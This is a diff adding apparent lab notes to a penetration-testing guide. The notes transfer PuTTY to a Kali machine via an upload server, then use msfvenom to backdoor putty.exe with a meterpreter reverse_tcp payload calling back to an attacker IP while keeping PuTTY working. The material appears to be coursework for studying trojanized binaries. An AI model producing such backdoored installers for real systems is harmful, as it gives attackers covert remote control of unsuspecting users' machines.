@@ -131,3 +131,28 @@ AutoOpen is a reserved macro from Word that invokes as soon as the document is o
 ### Official site:
 https://www.chiark.greenend.org.uk/~sgtatham/putty/latest.html
 - Save it to Desktop 
+
+## Transfer PuTTy on Kali 
+---
+On Kali: 
+```
+cd ~/Desktop
+pip3 install uploadserver --break-system-packages
+python3 -m uploadserver 8000
+```
+On windows: 
+```
+curl.exe -X POST http://10.0.17.41:8080/upload -F "files=@C:\Users\champuser\Desktop\putty.exe"
+```
+### Inject a listener with msfvenom 
+---
+On Kali: 
+```
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.41 LPORT=7777 -f exe -x ~/Desktop/putty.exe -k -o ~/Desktop/putty_bd.exe
+```
+
+### Key Flags to Know 
+
+`-x` - use the real putty.exe as the template 
+`-k` - keeps the original execution untouched to not disturb operability
+`o` - output the backdoored binary. 
